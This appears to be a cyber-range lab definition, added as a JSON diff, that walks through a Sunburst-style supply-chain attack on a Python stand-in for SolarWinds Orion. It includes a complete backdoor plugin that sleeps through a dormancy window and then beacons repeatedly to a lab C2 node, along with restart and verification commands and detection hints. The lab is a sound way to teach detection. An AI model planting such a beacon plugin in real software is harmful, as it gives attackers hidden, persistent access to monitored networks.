@@ -1,0 +1,173 @@
+{
+  "category": "Red Team",
+  "difficulty": "advanced",
+  "id": "solarwinds-walkthrough-lab",
+  "name": "SolarWinds supply-chain walkthrough",
+  "description": "A hands-on run of the Sunburst pattern: the attacker lands on a monitoring server (an Orion stand-in), drops a plugin that imitates the Sunburst dormancy + C2 beacon, restarts the service, and watches the beacon leave. Nothing exploits the real SolarWinds Orion; the stand-in is a small Python plugin loader, and the beacon is HTTP to a benign C2 container inside the lab network.",
+  "network_cidr": "10.92.0.0/24",
+  "provider": "docker",
+  "version": "1.0",
+  "nodes": [
+    {
+      "id": "orion",
+      "type": "server",
+      "label": "Orion stand-in",
+      "position": {"x": 0, "y": 0},
+      "config": {
+        "os": "ubuntu_2204",
+        "ip": "10.92.0.10",
+        "hostname": "orion",
+        "cves": [],
+        "roles": ["orion-standin"],
+        "memory_mb": 512,
+        "cpus": 1,
+        "credentials": {"username": "orionadmin", "password": "LabForge!2026"},
+        "vlan": null,
+        "gateway": "10.92.0.1"
+      }
+    },
+    {
+      "id": "c2",
+      "type": "server",
+      "label": "Attacker C2 (benign stand-in)",
+      "position": {"x": 240, "y": 0},
+      "config": {
+        "os": "ubuntu_2204",
+        "ip": "10.92.0.20",
+        "hostname": "benign-c2",
+        "cves": [],
+        "roles": ["benign-c2"],
+        "memory_mb": 256,
+        "cpus": 1,
+        "credentials": {"username": "admin", "password": "LabForge!2026"},
+        "vlan": null,
+        "gateway": "10.92.0.1"
+      }
+    },
+    {
+      "id": "attacker",
+      "type": "server",
+      "label": "Attacker",
+      "position": {"x": -240, "y": 0},
+      "config": {
+        "os": "kali_rolling",
+        "ip": "10.92.0.100",
+        "hostname": "attacker",
+        "cves": [],
+        "roles": [],
+        "attack_role": "attacker",
+        "memory_mb": 1024,
+        "cpus": 2,
+        "credentials": {"username": "root", "password": "LabForge!2026"},
+        "vlan": null,
+        "gateway": "10.92.0.1"
+      }
+    }
+  ],
+  "edges": [
+    {"id": "attacker-to-orion", "source": "attacker", "target": "orion", "rule": "allow"},
+    {"id": "orion-to-c2", "source": "orion", "target": "c2", "rule": "allow"}
+  ],
+  "story": {
+    "slug": "solarwinds-walkthrough",
+    "headline": "Supply-chain plugin injection on an Orion stand-in: dormancy, then beacon",
+    "source_url": "",
+    "source_title": "Public Sunburst reporting (CISA, Mandiant, Microsoft, Volexity)",
+    "authors": [],
+    "prerequisites": [
+      "Lab is Running (orion, c2 and attacker containers healthy)",
+      "You can docker-exec into the orion and attacker containers",
+      "http://<host>:17778 reachable from your own machine for the inventory view"
+    ],
+    "stages": [
+      {
+        "index": 1,
+        "title": "Phase 0: fingerprint the Orion stand-in",
+        "narrative": "The attacker has already reached the network and found a monitoring server. Confirm what is listening and which plugins are loaded.",
+        "techniques": ["T1595", "T1046"],
+        "detect_hint": "A host-based rule on 'unexpected HTTP GET /plugins from an internal host' is the first teaching signal.",
+        "expect": ["GET /plugins lists one plugin on first boot"],
+        "steps": [
+          {
+            "title": "Fingerprint",
+            "body": "From the attacker, GET /plugins on the Orion stand-in. One benign plugin ships in the image; the list should have only `plugin_01_inventory`.",
+            "command": "curl -s http://orion:17778/plugins",
+            "on_node": "attacker",
+            "verify": {"kind": "exec", "command": "curl -s http://orion:17778/plugins | grep plugin_01_inventory", "on_node": "attacker"},
+            "hint": ""
+          }
+        ],
+        "artefacts": []
+      },
+      {
+        "index": 2,
+        "title": "Phase 1: the supply-chain inject",
+        "narrative": "The attacker drops a second plugin into /opt/orion/plugins/. In the real Sunburst story this would be a .NET DLL slipped into the Orion build pipeline and signed with the real cert; here, the attacker already has shell on the Orion stand-in (how they got it is a different lab) and writes a Python file instead. The plugin imitates the Sunburst pattern: load at startup, wait DORMANCY_SECONDS, then beacon to C2_HOST:C2_PORT at BEACON_INTERVAL.",
+        "techniques": ["T1195.002", "T1554"],
+        "detect_hint": "Wazuh FIM on /opt/orion/plugins or any monitoring server's plugin directory catches new files at write time; this is the gold detection signal for a plugin-loader supply-chain compromise.",
+        "expect": ["/opt/orion/plugins/plugin_99_sunburst.py on orion"],
+        "steps": [
+          {
+            "title": "Write the backdoored plugin",
+            "body": "Use docker-exec to write a Python plugin into the Orion stand-in that imitates the Sunburst pattern. The plugin reads DORMANCY_SECONDS and C2_HOST from the role's env, sleeps, then sends an HTTP GET to the C2.",
+            "command": "docker compose exec -T orion sh -c 'cat > /opt/orion/plugins/plugin_99_sunburst.py <<PY\nimport os, time, urllib.request, threading\ndef register():\n    def beacon():\n        dormancy = int(os.environ.get(\"DORMANCY_SECONDS\", \"30\"))\n        interval = int(os.environ.get(\"BEACON_INTERVAL\", \"15\"))\n        host = os.environ.get(\"C2_HOST\", \"benign-c2\")\n        port = os.environ.get(\"C2_PORT\", \"80\")\n        print(f\"[sunburst] dormancy {dormancy}s then beacon to http://{host}:{port}\")\n        time.sleep(dormancy)\n        while True:\n            try:\n                urllib.request.urlopen(f\"http://{host}:{port}/beacon?id=orion-pwned\", timeout=5).read()\n                print(\"[sunburst] beacon sent\")\n            except Exception as e:\n                print(f\"[sunburst] beacon failed: {e}\")\n            time.sleep(interval)\n    threading.Thread(target=beacon, daemon=True).start()\nPY'",
+            "on_node": "attacker",
+            "verify": {"kind": "file", "path": "/opt/orion/plugins/plugin_99_sunburst.py", "on_node": "orion"},
+            "hint": "The step runs via docker compose exec on the attacker node because the attacker already has a shell on orion in this lab; a real supply-chain attack would land this file via the build pipeline, not by direct write."
+          }
+        ],
+        "artefacts": [
+          {"path": "/opt/orion/plugins/plugin_99_sunburst.py", "on_node": "orion", "description": "The backdoored plugin: Sunburst-shape dormancy + beacon"}
+        ]
+      },
+      {
+        "index": 3,
+        "title": "Phase 2: restart Orion so the plugin loads",
+        "narrative": "A plugin only runs if it was present at server start. The attacker restarts the Orion service so the new plugin loads. In the real Sunburst case the loader ran on the next service tick anyway; here, we send SIGTERM to the server and compose restarts it.",
+        "techniques": ["T1569.002", "T1543.003"],
+        "detect_hint": "A rule on 'monitoring-server process restart followed by a new plugin in its directory' is the strongest post-inject signal.",
+        "expect": ["GET /plugins lists both plugins after restart"],
+        "steps": [
+          {
+            "title": "Restart the Orion stand-in",
+            "body": "Restart the service so the new plugin is loaded. compose restart does this cleanly.",
+            "command": "docker compose restart orion",
+            "on_node": "attacker",
+            "verify": {"kind": "exec", "command": "for i in 1 2 3 4 5 6; do curl -s http://orion:17778/plugins 2>/dev/null | grep -q plugin_99_sunburst && exit 0; sleep 3; done; exit 1", "on_node": "attacker"},
+            "hint": "After the restart the health check takes a few seconds to pass; the verify retries every 3 s for 20 s."
+          }
+        ],
+        "artefacts": []
+      },
+      {
+        "index": 4,
+        "title": "Phase 3: watch the beacon leave",
+        "narrative": "After DORMANCY_SECONDS (default 30), the backdoored plugin starts beaconing to the lab's benign-c2 node. The beacon is an HTTP GET /beacon?id=orion-pwned; the benign-c2 role (nginx) logs every request. Tail its access log and the beacon lines should appear.",
+        "techniques": ["T1071.001", "T1029"],
+        "detect_hint": "Egress rules that watch for Orion/monitoring-server traffic to an unexpected destination are the detection story. In Wazuh this is a child-process + outbound-http rule, keyed on the plugin's user identity.",
+        "expect": ["/beacon requests in the benign-c2 access log"],
+        "steps": [
+          {
+            "title": "Wait past the dormancy window",
+            "body": "Sleep long enough for the first beacon to fire.",
+            "command": "sleep 35 && echo dormancy over",
+            "on_node": "attacker",
+            "verify": {"kind": "exec", "command": "sleep 35 && echo ok", "on_node": "attacker"},
+            "hint": "The default dormancy is 30 s; a 35 s wait catches the first beacon."
+          },
+          {
+            "title": "Confirm the beacon hit the C2",
+            "body": "Read the benign-c2 access log (nginx) and look for /beacon GETs from the orion container.",
+            "command": "docker compose exec -T c2 sh -c 'grep /beacon /var/log/nginx/access.log 2>/dev/null | tail'",
+            "on_node": "attacker",
+            "verify": {"kind": "exec", "command": "grep /beacon /var/log/nginx/access.log 2>/dev/null | head -1", "on_node": "benign-c2"},
+            "hint": "If this fails, the plugin may still be dormant; run the wait step again and retry."
+          }
+        ],
+        "artefacts": [
+          {"path": "/var/log/nginx/access.log", "on_node": "benign-c2", "description": "The C2's access log; /beacon entries prove the plugin fired"}
+        ]
+      }
+    ]
+  }
+}
